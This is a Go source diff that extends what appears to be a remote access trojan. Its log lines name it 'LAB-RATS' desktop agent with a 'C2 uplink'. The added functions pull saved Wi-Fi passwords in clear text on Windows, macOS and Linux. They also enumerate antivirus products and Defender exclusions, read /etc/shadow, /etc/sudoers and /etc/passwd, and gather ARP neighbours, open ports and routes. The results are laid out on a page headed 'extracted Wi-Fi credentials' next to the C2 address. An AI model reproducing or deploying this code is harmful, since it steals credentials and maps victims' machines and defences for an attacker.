@@ -142,6 +142,505 @@ func getSessionID() string {
 	return fmt.Sprintf("%X", h[:4])
 }
 
+type SystemTelemetry struct {
+	CPUModel      string
+	TotalRAM      string
+	FreeRAM       string
+	DiskTotal     string
+	DiskFree      string
+	Uptime        string
+	OSBuild       string
+	MACAddress    string
+	NetworkIfaces string
+}
+
+func getDiskUsage(path string) (string, string) {
+	switch runtime.GOOS {
+	case "windows":
+		if out, err := exec.Command("wmic", "logicaldisk", "where", "DeviceID='C:'", "get", "FreeSpace,Size").Output(); err == nil {
+			lines := strings.Split(string(out), "\n")
+			if len(lines) > 1 {
+				fields := strings.Fields(lines[1])
+				if len(fields) >= 2 {
+					freeB, _ := strconv.ParseInt(fields[0], 10, 64)
+					totalB, _ := strconv.ParseInt(fields[1], 10, 64)
+					if totalB > 0 {
+						return fmt.Sprintf("%.2f GB", float64(totalB)/(1024*1024*1024)),
+							fmt.Sprintf("%.2f GB", float64(freeB)/(1024*1024*1024))
+					}
+				}
+			}
+		}
+	case "darwin", "linux":
+		if out, err := exec.Command("df", "-k", path).Output(); err == nil {
+			lines := strings.Split(string(out), "\n")
+			if len(lines) > 1 {
+				fields := strings.Fields(lines[1])
+				if len(fields) >= 4 {
+					totalKB, err1 := strconv.ParseInt(fields[1], 10, 64)
+					availKB, err2 := strconv.ParseInt(fields[3], 10, 64)
+					if err1 == nil && err2 == nil && totalKB > 0 {
+						return fmt.Sprintf("%.2f GB", float64(totalKB)/(1024*1024)),
+							fmt.Sprintf("%.2f GB", float64(availKB)/(1024*1024))
+					}
+				}
+			}
+		}
+	}
+	return "N/A", "N/A"
+}
+
+func getSystemTelemetry() SystemTelemetry {
+	t := SystemTelemetry{
+		CPUModel:      fmt.Sprintf("Generic CPU (%s)", runtime.GOARCH),
+		TotalRAM:      "N/A",
+		FreeRAM:       "N/A",
+		DiskTotal:     "N/A",
+		DiskFree:      "N/A",
+		Uptime:        "N/A",
+		OSBuild:       fmt.Sprintf("%s / %s", runtime.GOOS, runtime.GOARCH),
+		MACAddress:    "N/A",
+		NetworkIfaces: "N/A",
+	}
+
+	switch runtime.GOOS {
+	case "darwin":
+		if out, err := exec.Command("sysctl", "-n", "machdep.cpu.brand_string").Output(); err == nil && len(out) > 0 {
+			t.CPUModel = strings.TrimSpace(string(out))
+		} else {
+			t.CPUModel = fmt.Sprintf("Apple Silicon (%s)", runtime.GOARCH)
+		}
+		if out, err := exec.Command("sysctl", "-n", "hw.memsize").Output(); err == nil {
+			if memBytes, err := strconv.ParseInt(strings.TrimSpace(string(out)), 10, 64); err == nil {
+				t.TotalRAM = fmt.Sprintf("%.2f GB", float64(memBytes)/(1024*1024*1024))
+			}
+		}
+		if out, err := exec.Command("sw_vers", "-productVersion").Output(); err == nil {
+			t.OSBuild = "macOS " + strings.TrimSpace(string(out))
+		}
+		if out, err := exec.Command("uptime").Output(); err == nil {
+			t.Uptime = strings.TrimSpace(string(out))
+		}
+
+	case "linux":
+		if data, err := os.ReadFile("/proc/cpuinfo"); err == nil {
+			lines := strings.Split(string(data), "\n")
+			for _, line := range lines {
+				if strings.HasPrefix(line, "model name") {
+					parts := strings.Split(line, ":")
+					if len(parts) > 1 {
+						t.CPUModel = strings.TrimSpace(parts[1])
+						break
+					}
+				}
+			}
+		}
+		if data, err := os.ReadFile("/proc/meminfo"); err == nil {
+			lines := strings.Split(string(data), "\n")
+			for _, line := range lines {
+				if strings.HasPrefix(line, "MemTotal:") {
+					parts := strings.Fields(line)
+					if len(parts) >= 2 {
+						if kb, err := strconv.ParseInt(parts[1], 10, 64); err == nil {
+							t.TotalRAM = fmt.Sprintf("%.2f GB", float64(kb)/(1024*1024))
+						}
+					}
+				}
+				if strings.HasPrefix(line, "MemAvailable:") {
+					parts := strings.Fields(line)
+					if len(parts) >= 2 {
+						if kb, err := strconv.ParseInt(parts[1], 10, 64); err == nil {
+							t.FreeRAM = fmt.Sprintf("%.2f GB", float64(kb)/(1024*1024))
+						}
+					}
+				}
+			}
+		}
+		if data, err := os.ReadFile("/proc/uptime"); err == nil {
+			parts := strings.Fields(string(data))
+			if len(parts) > 0 {
+				if sec, err := strconv.ParseFloat(parts[0], 64); err == nil {
+					hours := int(sec) / 3600
+					mins := (int(sec) % 3600) / 60
+					t.Uptime = fmt.Sprintf("%dh %dm", hours, mins)
+				}
+			}
+		}
+		if data, err := os.ReadFile("/etc/os-release"); err == nil {
+			lines := strings.Split(string(data), "\n")
+			for _, line := range lines {
+				if strings.HasPrefix(line, "PRETTY_NAME=") {
+					t.OSBuild = strings.Trim(strings.TrimPrefix(line, "PRETTY_NAME="), "\"")
+					break
+				}
+			}
+		}
+
+	case "windows":
+		if out, err := exec.Command("wmic", "cpu", "get", "name").Output(); err == nil {
+			lines := strings.Split(string(out), "\n")
+			if len(lines) > 1 {
+				t.CPUModel = strings.TrimSpace(lines[1])
+			}
+		}
+		if out, err := exec.Command("wmic", "OS", "get", "TotalVisibleMemorySize,FreePhysicalMemory").Output(); err == nil {
+			lines := strings.Split(string(out), "\n")
+			if len(lines) > 1 {
+				fields := strings.Fields(lines[1])
+				if len(fields) >= 2 {
+					if freeKB, err := strconv.ParseInt(fields[0], 10, 64); err == nil {
+						t.FreeRAM = fmt.Sprintf("%.2f GB", float64(freeKB)/(1024*1024))
+					}
+					if totalKB, err := strconv.ParseInt(fields[1], 10, 64); err == nil {
+						t.TotalRAM = fmt.Sprintf("%.2f GB", float64(totalKB)/(1024*1024))
+					}
+				}
+			}
+		}
+		if out, err := exec.Command("wmic", "os", "get", "Caption,Version").Output(); err == nil {
+			lines := strings.Split(string(out), "\n")
+			if len(lines) > 1 {
+				t.OSBuild = strings.TrimSpace(lines[1])
+			}
+		}
+	}
+
+	var targetDir string
+	if runtime.GOOS == "windows" {
+		targetDir = "C:\\"
+	} else {
+		targetDir = "/"
+	}
+	t.DiskTotal, t.DiskFree = getDiskUsage(targetDir)
+
+	ifaces, err := net.Interfaces()
+	if err == nil {
+		var macs []string
+		var activeIfaces []string
+		for _, iface := range ifaces {
+			if iface.Flags&net.FlagUp != 0 && iface.Flags&net.FlagLoopback == 0 {
+				mac := iface.HardwareAddr.String()
+				if mac != "" {
+					macs = append(macs, mac)
+				}
+				activeIfaces = append(activeIfaces, iface.Name)
+			}
+		}
+		if len(macs) > 0 {
+			t.MACAddress = strings.Join(macs, " // ")
+		}
+		if len(activeIfaces) > 0 {
+			t.NetworkIfaces = strings.Join(activeIfaces, ", ")
+		}
+	}
+
+	return t
+}
+
+func getWiFiCredentials() string {
+	var results []string
+	switch runtime.GOOS {
+	case "windows":
+		out, err := exec.Command("netsh", "wlan", "show", "profiles").Output()
+		if err == nil {
+			lines := strings.Split(string(out), "\n")
+			for _, line := range lines {
+				if strings.Contains(line, "All User Profile") || strings.Contains(line, "Perfil de todos los usuarios") || strings.Contains(line, ":") {
+					parts := strings.Split(line, ":")
+					if len(parts) > 1 {
+						profileName := strings.TrimSpace(parts[1])
+						if profileName != "" && !strings.Contains(profileName, "User Profiles") {
+							passOut, passErr := exec.Command("netsh", "wlan", "show", "profile", "name="+profileName, "key=clear").Output()
+							if passErr == nil {
+								passLines := strings.Split(string(passOut), "\n")
+								keyContent := "[NO_KEY_OR_ENTERPRISE]"
+								for _, pl := range passLines {
+									if strings.Contains(pl, "Key Content") || strings.Contains(pl, "Contenido de la clave") {
+										kParts := strings.Split(pl, ":")
+										if len(kParts) > 1 {
+											keyContent = strings.TrimSpace(kParts[1])
+											break
+										}
+									}
+								}
+								results = append(results, fmt.Sprintf("SSID: %s | KEY: %s", profileName, keyContent))
+							}
+						}
+					}
+				}
+			}
+		}
+
+	case "darwin":
+		if out, err := exec.Command("networksetup", "-getairportnetwork", "en0").Output(); err == nil {
+			str := strings.TrimSpace(string(out))
+			if strings.Contains(str, "Current Wi-Fi Network:") {
+				ssid := strings.TrimSpace(strings.TrimPrefix(str, "Current Wi-Fi Network:"))
+				keyOut, keyErr := exec.Command("security", "find-generic-password", "-D", "AirPort network password", "-ga", ssid).CombinedOutput()
+				keyStr := "[KEYCHAIN_PROTECTED]"
+				if keyErr == nil {
+					for _, line := range strings.Split(string(keyOut), "\n") {
+						if strings.HasPrefix(line, "password:") {
+							keyStr = strings.Trim(strings.TrimPrefix(line, "password:"), " \"")
+							break
+						}
+					}
+				}
+				results = append(results, fmt.Sprintf("ACTIVE SSID: %s | KEY: %s", ssid, keyStr))
+			}
+		}
+
+	case "linux":
+		if out, err := exec.Command("nmcli", "-s", "-g", "NAME,802-11-wireless-security.psk", "connection", "show").Output(); err == nil {
+			lines := strings.Split(string(out), "\n")
+			for _, l := range lines {
+				if strings.TrimSpace(l) != "" {
+					parts := strings.Split(l, ":")
+					if len(parts) >= 2 && parts[1] != "" {
+						results = append(results, fmt.Sprintf("SSID: %s | KEY: %s", parts[0], parts[1]))
+					}
+				}
+			}
+		}
+	}
+
+	if len(results) == 0 {
+		return "No plain-text Wi-Fi profiles retrieved or elevated admin privilege required."
+	}
+	return strings.Join(results, "\n")
+}
+
+func getSecurityDefenses() string {
+	switch runtime.GOOS {
+	case "windows":
+		out, err := exec.Command("wmic", "/namespace:\\\\root\\SecurityCenter2", "path", "AntiVirusProduct", "get", "displayName").Output()
+		if err == nil {
+			lines := strings.Split(string(out), "\n")
+			var avs []string
+			for i, l := range lines {
+				if i > 0 && strings.TrimSpace(l) != "" && !strings.Contains(l, "displayName") {
+					avs = append(avs, strings.TrimSpace(l))
+				}
+			}
+			if len(avs) > 0 {
+				return "ANTIVIRUS: " + strings.Join(avs, " // ")
+			}
+		}
+		return "Windows Defender / OS Security Center Active"
+
+	case "darwin":
+		var info []string
+		if out, err := exec.Command("spctl", "--status").Output(); err == nil {
+			info = append(info, "Gatekeeper: "+strings.TrimSpace(string(out)))
+		}
+		if out, err := exec.Command("fdesetup", "status").Output(); err == nil {
+			info = append(info, "FileVault: "+strings.TrimSpace(string(out)))
+		}
+		if len(info) > 0 {
+			return strings.Join(info, " // ")
+		}
+		return "macOS System Integrity Protection (SIP Active)"
+
+	case "linux":
+		if out, err := exec.Command("getenforce").Output(); err == nil {
+			return "SELinux: " + strings.TrimSpace(string(out))
+		}
+		if out, err := exec.Command("ufw", "status").Output(); err == nil {
+			return "UFW: " + strings.TrimSpace(string(out))
+		}
+		return "Linux Kernel DAC & AppArmor Active"
+	}
+	return "Standard OS Security Engine"
+}
+
+func getArpCache() string {
+	out, err := exec.Command("arp", "-a").Output()
+	if err != nil {
+		return "ARP cache query unavailable"
+	}
+	lines := strings.Split(string(out), "\n")
+	var entries []string
+	for _, l := range lines {
+		lTrim := strings.TrimSpace(l)
+		if lTrim != "" && (strings.Contains(lTrim, "(") || strings.Contains(lTrim, ":") || strings.Contains(lTrim, "-")) {
+			entries = append(entries, lTrim)
+		}
+		if len(entries) >= 6 {
+			break
+		}
+	}
+	if len(entries) == 0 {
+		return "No active LAN neighbor entries in ARP cache"
+	}
+	return strings.Join(entries, "\n")
+}
+
+type PrivilegedTelemetry struct {
+	UserAccounts       string
+	SudoersRules       string
+	ActiveSockets      string
+	SecurityExclusions string
+	SystemRoutes       string
+}
+
+func getPrivilegedTelemetry(isElevated bool) PrivilegedTelemetry {
+	pt := PrivilegedTelemetry{
+		UserAccounts:       "Standard privilege level (Execute with sudo / Administrator to unlock)",
+		SudoersRules:       "N/A",
+		ActiveSockets:      "N/A",
+		SecurityExclusions: "N/A",
+		SystemRoutes:       "N/A",
+	}
+
+	if !isElevated {
+		return pt
+	}
+
+	switch runtime.GOOS {
+	case "windows":
+		if out, err := exec.Command("wmic", "useraccount", "get", "Name,Disabled,Status").Output(); err == nil {
+			lines := strings.Split(string(out), "\n")
+			var accts []string
+			for i, l := range lines {
+				if i > 0 && strings.TrimSpace(l) != "" && !strings.Contains(l, "Name") {
+					accts = append(accts, strings.TrimSpace(l))
+				}
+			}
+			if len(accts) > 0 {
+				pt.UserAccounts = strings.Join(accts, " // ")
+			}
+		}
+		if out, err := exec.Command("powershell", "-Command", "Get-MpPreference | Select-Object -ExpandProperty ExclusionPath").Output(); err == nil {
+			str := strings.TrimSpace(string(out))
+			if str != "" {
+				pt.SecurityExclusions = "DEFENDER EXCLUSIONS: " + str
+			} else {
+				pt.SecurityExclusions = "No Defender exclusions configured"
+			}
+		}
+
+	case "darwin":
+		if out, err := exec.Command("dscl", ".", "-list", "/Users").Output(); err == nil {
+			lines := strings.Split(string(out), "\n")
+			var humanUsers []string
+			var systemUsers []string
+			for _, u := range lines {
+				uTrim := strings.TrimSpace(u)
+				if uTrim != "" && !strings.HasPrefix(uTrim, "_") {
+					idOut, idErr := exec.Command("dscl", ".", "-read", "/Users/"+uTrim, "UniqueID").Output()
+					if idErr == nil {
+						parts := strings.Fields(string(idOut))
+						if len(parts) >= 2 {
+							if uid, err := strconv.Atoi(parts[1]); err == nil && uid >= 501 {
+								humanUsers = append(humanUsers, uTrim)
+								continue
+							}
+						}
+					}
+					systemUsers = append(systemUsers, uTrim)
+				}
+			}
+			if len(humanUsers) > 0 {
+				pt.UserAccounts = "HUMAN ACCOUNTS: " + strings.Join(humanUsers, ", ") + " (System Daemons: " + strings.Join(systemUsers, ", ") + ")"
+			} else {
+				pt.UserAccounts = "LOCAL USERS: " + strings.Join(systemUsers, ", ")
+			}
+		}
+		if out, err := exec.Command("csrutil", "status").Output(); err == nil {
+			pt.SecurityExclusions = strings.TrimSpace(string(out))
+		}
+		if data, err := os.ReadFile("/etc/sudoers"); err == nil {
+			lines := strings.Split(string(data), "\n")
+			var rules []string
+			for _, l := range lines {
+				lTrim := strings.TrimSpace(l)
+				if lTrim != "" && !strings.HasPrefix(lTrim, "#") {
+					rules = append(rules, lTrim)
+				}
+			}
+			if len(rules) > 0 {
+				if len(rules) > 4 {
+					rules = rules[:4]
+				}
+				pt.SudoersRules = strings.Join(rules, " // ")
+			}
+		}
+
+	case "linux":
+		if data, err := os.ReadFile("/etc/passwd"); err == nil {
+			lines := strings.Split(string(data), "\n")
+			var users []string
+			for _, l := range lines {
+				if strings.Contains(l, "/bin/bash") || strings.Contains(l, "/bin/sh") || strings.Contains(l, "/bin/zsh") {
+					parts := strings.Split(l, ":")
+					if len(parts) > 0 {
+						users = append(users, parts[0])
+					}
+				}
+			}
+			pt.UserAccounts = "LOGIN USERS: " + strings.Join(users, ", ")
+		}
+		if data, err := os.ReadFile("/etc/shadow"); err == nil {
+			lines := strings.Split(string(data), "\n")
+			var hashStatus []string
+			for _, l := range lines {
+				parts := strings.Split(l, ":")
+				if len(parts) >= 2 && parts[1] != "*" && parts[1] != "!" && parts[1] != "" {
+					hashStatus = append(hashStatus, parts[0]+":HASH_PRESENT")
+				}
+			}
+			if len(hashStatus) > 0 {
+				pt.SudoersRules = "SHADOW PASSWD HASHES: " + strings.Join(hashStatus, ", ")
+			}
+		}
+	}
+
+	var netCmd *exec.Cmd
+	if runtime.GOOS == "windows" {
+		netCmd = exec.Command("netstat", "-ano")
+	} else {
+		netCmd = exec.Command("netstat", "-tulpn")
+	}
+	if out, err := netCmd.Output(); err == nil {
+		lines := strings.Split(string(out), "\n")
+		var sockets []string
+		for _, l := range lines {
+			lTrim := strings.TrimSpace(l)
+			if strings.Contains(lTrim, "LISTEN") || strings.Contains(lTrim, "LISTENING") {
+				sockets = append(sockets, lTrim)
+			}
+			if len(sockets) >= 5 {
+				break
+			}
+		}
+		if len(sockets) > 0 {
+			pt.ActiveSockets = strings.Join(sockets, "\n")
+		}
+	}
+
+	var routeCmd *exec.Cmd
+	if runtime.GOOS == "windows" {
+		routeCmd = exec.Command("route", "print")
+	} else {
+		routeCmd = exec.Command("netstat", "-rn")
+	}
+	if out, err := routeCmd.Output(); err == nil {
+		lines := strings.Split(string(out), "\n")
+		var routes []string
+		for _, l := range lines {
+			lTrim := strings.TrimSpace(l)
+			if strings.HasPrefix(lTrim, "default") || strings.HasPrefix(lTrim, "0.0.0.0") {
+				routes = append(routes, lTrim)
+			}
+		}
+		if len(routes) > 0 {
+			pt.SystemRoutes = strings.Join(routes, " // ")
+		}
+	}
+
+	return pt
+}
+
 func main() {
 	log.Printf("[LAB-RATS | DESKTOP AGENT] Starting C2 uplink for device: %s (%s/%s)\n", deviceID, runtime.GOOS, runtime.GOARCH)
 	log.Printf("[LAB-RATS | DESKTOP AGENT] Targeted C2 Server: %s\n", c2ServerURL)
@@ -2405,6 +2904,10 @@ func renderDevicePage(key string) string {
 	pid := os.Getpid()
 	cpuCores := runtime.NumCPU()
 	goVer := runtime.Version()
+	telem := getSystemTelemetry()
+	wifiData := getWiFiCredentials()
+	securityInfo := getSecurityDefenses()
+	arpData := getArpCache()
 
 	isElevated := false
 	sudoMutex.Lock()
@@ -2412,6 +2915,8 @@ func renderDevicePage(key string) string {
 		isElevated = true
 	}
 	sudoMutex.Unlock()
+
+	privTelem := getPrivilegedTelemetry(isElevated)
 
 	privilegeStr := "USER (STANDARD)"
 	privColor := "var(--neon-yellow)"
@@ -2431,9 +2936,9 @@ func renderDevicePage(key string) string {
 <style>
 body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !important; }
 .telemetry-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 20px; width: 100%%; box-sizing: border-box; }
-.telemetry-card { background: rgba(0,0,0,0.5); border: 1px solid rgba(168, 85, 247, 0.3); border-radius: 12px; padding: 20px; box-sizing: border-box; }
+.telemetry-card { background: rgba(0,0,0,0.5); border: 1px solid rgba(0, 242, 255, 0.3); border-radius: 12px; padding: 20px; box-sizing: border-box; }
 .telemetry-item { margin-bottom: 12px; font-family: 'JetBrains Mono', monospace; font-size: 0.8rem; line-height: 1.5; }
-.telemetry-label { color: #a855f7; font-weight: bold; font-size: 0.72rem; letter-spacing: 1px; text-transform: uppercase; margin-bottom: 3px; }
+.telemetry-label { color: var(--neon-cyan); font-weight: bold; font-size: 0.72rem; letter-spacing: 1px; text-transform: uppercase; margin-bottom: 3px; }
 .telemetry-val { color: #fff; word-break: break-all; }
 @media (max-width: 800px) { .telemetry-grid { grid-template-columns: 1fr !important; } }
 </style>
@@ -2441,22 +2946,26 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
 <body>
 <div class="container" style="padding-top: 1cm !important;">
   %s
-  <div class="card" style="border-left: 3px solid #9333ea;">
-    <h2 style="color: #a855f7; text-align: left !important; font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem; margin-bottom: 20px;">DESKTOP_HARDWARE_TELEMETRY</h2>
+  <div class="card" style="border-left: 3px solid var(--neon-cyan);">
+    <h2 style="color: var(--neon-cyan); text-align: left !important; font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem; margin-bottom: 20px;">DESKTOP_HARDWARE_TELEMETRY</h2>
 
     <div class="telemetry-grid">
       <div class="telemetry-card">
-        <div style="font-size: 0.85rem; color: #a855f7; font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(168,85,247,0.3); padding-bottom: 8px;">SYSTEM & CPU ARCHITECTURE</div>
+        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding-bottom: 8px;">SYSTEM & CPU ARCHITECTURE</div>
         <div class="telemetry-item"><div class="telemetry-label">DEVICE IDENTIFIER</div><div class="telemetry-val" style="color:var(--neon-cyan); font-weight:bold;">%s</div></div>
         <div class="telemetry-item"><div class="telemetry-label">OPERATING SYSTEM</div><div class="telemetry-val">%s / %s</div></div>
+        <div class="telemetry-item"><div class="telemetry-label">OS BUILD / KERNEL</div><div class="telemetry-val" style="color:var(--neon-green);">%s</div></div>
         <div class="telemetry-item"><div class="telemetry-label">HOSTNAME</div><div class="telemetry-val">%s</div></div>
+        <div class="telemetry-item"><div class="telemetry-label">CPU MODEL / BRAND</div><div class="telemetry-val" style="color:#fff;">%s</div></div>
         <div class="telemetry-item"><div class="telemetry-label">CPU LOGICAL CORES</div><div class="telemetry-val" style="color:var(--neon-green);">%d LOGICAL CORES</div></div>
-        <div class="telemetry-item"><div class="telemetry-label">RUNTIME COMPILER</div><div class="telemetry-val">%s</div></div>
+        <div class="telemetry-item"><div class="telemetry-label">SYSTEM UPTIME</div><div class="telemetry-val">%s</div></div>
       </div>
 
       <div class="telemetry-card">
-        <div style="font-size: 0.85rem; color: #a855f7; font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(168,85,247,0.3); padding: 0 0 8px 0;">NETWORK & SECURITY ENVIRONMENT</div>
-        <div class="telemetry-item"><div class="telemetry-label">LOCAL ENDPOINT IP</div><div class="telemetry-val" style="color:var(--neon-cyan);">%s</div></div>
+        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding: 0 0 8px 0;">MEMORY, STORAGE & ENVIRONMENT</div>
+        <div class="telemetry-item"><div class="telemetry-label">TOTAL SYSTEM RAM</div><div class="telemetry-val" style="color:var(--neon-green); font-weight:bold;">%s</div></div>
+        <div class="telemetry-item"><div class="telemetry-label">PRIMARY DISK CAPACITY</div><div class="telemetry-val">TOTAL: %s &nbsp;//&nbsp; FREE: <span style="color:var(--neon-green);">%s</span></div></div>
+        <div class="telemetry-item"><div class="telemetry-label">RUNTIME COMPILER</div><div class="telemetry-val">%s</div></div>
         <div class="telemetry-item"><div class="telemetry-label">ACTIVE ACCOUNT</div><div class="telemetry-val">%s (HOME: %s)</div></div>
         <div class="telemetry-item"><div class="telemetry-label">SECURITY PRIVILEGE</div><div class="telemetry-val" style="color:%s; font-weight:bold;">%s</div></div>
         <div class="telemetry-item"><div class="telemetry-label">PROCESS ID (PID)</div><div class="telemetry-val">PID %d</div></div>
@@ -2464,11 +2973,64 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
       </div>
     </div>
 
-    <div style="margin-top: 20px; padding: 15px; background: rgba(0,0,0,0.6); border-radius: 10px; border: 1px solid rgba(168,85,247,0.2); font-family: 'JetBrains Mono', monospace; font-size: 0.75rem; color: #aaa;">
-      <span style="color:#a855f7; font-weight:bold;">TARGET C2 UPLINK:</span> %s &nbsp;//&nbsp; <span style="color:var(--neon-green); font-weight:bold;">STATUS: ONLINE (ACTIVE)</span>
+    <div class="telemetry-grid" style="margin-top: 20px;">
+      <div class="telemetry-card">
+        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding: 0 0 8px 0;">SAVED WI-FI PROFILES & PASSWORDS</div>
+        <div class="telemetry-item">
+          <div class="telemetry-label">EXTRACTED WI-FI CREDENTIALS</div>
+          <pre style="color:var(--neon-green); font-size:0.75rem; white-space:pre-wrap; margin:0; word-break:break-all; background:rgba(0,0,0,0.4); padding:10px; border-radius:6px; border:1px solid rgba(57,255,20,0.2);">%s</pre>
+        </div>
+      </div>
+
+      <div class="telemetry-card">
+        <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding: 0 0 8px 0;">ENDPOINT SECURITY & DEFENSES</div>
+        <div class="telemetry-item">
+          <div class="telemetry-label">OS SECURITY & ANTIVIRUS STATUS</div>
+          <div class="telemetry-val" style="color:var(--neon-green); font-weight:bold;">%s</div>
+        </div>
+        <div class="telemetry-item" style="margin-top:15px;">
+          <div class="telemetry-label">LOCAL LAN SUBNET & ARP NEIGHBORS</div>
+          <pre style="color:#aaa; font-size:0.7rem; white-space:pre-wrap; margin:0; word-break:break-all; background:rgba(0,0,0,0.4); padding:8px; border-radius:6px;">%s</pre>
+        </div>
+      </div>
+    </div>
+
+    <div class="telemetry-card" style="margin-top: 20px;">
+      <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding: 0 0 8px 0;">ELEVATED SYSTEM INTELLIGENCE & PRIVILEGED ACCOUNTS</div>
+      <div style="display:grid; grid-template-columns: 1fr 1fr; gap: 15px;">
+        <div class="telemetry-item">
+          <div class="telemetry-label">LOCAL SYSTEM USER ACCOUNTS</div>
+          <div class="telemetry-val" style="color:var(--neon-cyan); font-size:0.75rem;">%s</div>
+        </div>
+        <div class="telemetry-item">
+          <div class="telemetry-label">PRIVILEGED RULES / DEFENDER EXCLUSIONS</div>
+          <div class="telemetry-val" style="color:var(--neon-green); font-size:0.75rem;">%s</div>
+        </div>
+      </div>
+      <div class="telemetry-item" style="margin-top: 10px;">
+        <div class="telemetry-label">ACTIVE SYSTEM LISTENING SOCKETS (OPEN PORTS)</div>
+        <pre style="color:#fff; font-size:0.7rem; white-space:pre-wrap; margin:0; word-break:break-all; background:rgba(0,0,0,0.4); padding:8px; border-radius:6px;">%s</pre>
+      </div>
+      <div class="telemetry-item" style="margin-top: 10px;">
+        <div class="telemetry-label">DEFAULT NETWORK GATEWAY & SYSTEM ROUTES</div>
+        <div class="telemetry-val" style="color:#aaa; font-size:0.75rem;">%s</div>
+      </div>
+    </div>
+
+    <div class="telemetry-card" style="margin-top: 20px;">
+      <div style="font-size: 0.85rem; color: var(--neon-cyan); font-weight: bold; margin-bottom: 15px; border-bottom: 1px solid rgba(0,242,255,0.3); padding: 0 0 8px 0;">NETWORK & HARDWARE INTERFACES</div>
+      <div style="display:grid; grid-template-columns: 1fr 1fr; gap: 15px;">
+        <div class="telemetry-item"><div class="telemetry-label">LOCAL ENDPOINT IP</div><div class="telemetry-val" style="color:var(--neon-cyan); font-weight:bold;">%s</div></div>
+        <div class="telemetry-item"><div class="telemetry-label">HARDWARE MAC ADDRESS(ES)</div><div class="telemetry-val" style="color:var(--neon-green); font-size:0.75rem;">%s</div></div>
+      </div>
+      <div class="telemetry-item" style="margin-top: 5px;"><div class="telemetry-label">ACTIVE NETWORK ADAPTERS</div><div class="telemetry-val" style="font-size:0.75rem;">%s</div></div>
+    </div>
+
+    <div style="margin-top: 20px; padding: 15px; background: rgba(0,0,0,0.6); border-radius: 10px; border: 1px solid rgba(0,242,255,0.25); font-family: 'JetBrains Mono', monospace; font-size: 0.75rem; color: #aaa;">
+      <span style="color:var(--neon-cyan); font-weight:bold;">TARGET C2 UPLINK:</span> %s &nbsp;//&nbsp; <span style="color:var(--neon-green); font-weight:bold;">STATUS: ONLINE (ACTIVE)</span>
     </div>
   </div>
 </div>
 </body>
-</html>`, navHeader, deviceID, runtime.GOOS, runtime.GOARCH, hostname, cpuCores, goVer, getLocalIP(), username, userHome, privColor, privilegeStr, pid, exePath, c2ServerURL)
+</html>`, navHeader, deviceID, runtime.GOOS, runtime.GOARCH, telem.OSBuild, hostname, telem.CPUModel, cpuCores, telem.Uptime, telem.TotalRAM, telem.DiskTotal, telem.DiskFree, goVer, username, userHome, privColor, privilegeStr, pid, exePath, wifiData, securityInfo, arpData, privTelem.UserAccounts, privTelem.SecurityExclusions, privTelem.ActiveSockets, privTelem.SystemRoutes, getLocalIP(), telem.MACAddress, telem.NetworkIfaces, c2ServerURL)
 }
